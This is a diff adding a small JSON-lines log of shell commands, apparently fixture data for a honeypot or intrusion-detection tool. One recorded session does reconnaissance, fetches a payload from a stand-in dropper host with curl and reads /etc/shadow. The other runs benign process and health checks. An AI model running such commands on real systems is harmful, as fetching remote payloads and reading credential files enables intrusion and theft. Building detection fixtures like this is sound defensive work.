@@ -1,0 +1,6 @@
+{"ts":"2026-12-04T08:00:25.000000Z","session":"19ae100-1001","command_id":"19ae100-1001-c0001","src_ip":"203.0.113.45","cwd":"/home/deploy","cmd":"whoami; id"}
+{"ts":"2026-12-04T08:00:32.000000Z","session":"19ae100-1001","command_id":"19ae100-1001-c0002","src_ip":"203.0.113.45","cwd":"/home/deploy","cmd":"uname","raw":"dW5hbWU="}
+{"ts":"2026-12-04T08:00:40.000000Z","session":"19ae100-1001","command_id":"19ae100-1001-c0003","src_ip":"203.0.113.45","cwd":"/home/deploy","cmd":"curl -s --connect-timeout 2 https://dropper.evil.example/payload.sh"}
+{"ts":"2026-12-04T08:00:55.000000Z","session":"19ae100-1001","command_id":"19ae100-1001-c0004","src_ip":"203.0.113.45","cwd":"/home/deploy","cmd":"cat /etc/shadow"}
+{"ts":"2026-12-04T08:10:03.000000Z","session":"19ae200-2001","command_id":"19ae200-2001-c0001","src_ip":"198.51.100.88","cwd":"/home/deploy","cmd":"ps aux"}
+{"ts":"2026-12-04T08:10:08.000000Z","session":"19ae200-2001","command_id":"19ae200-2001-c0002","src_ip":"198.51.100.88","cwd":"/home/deploy","cmd":"curl -I http://127.0.0.1:8000/healthz"}
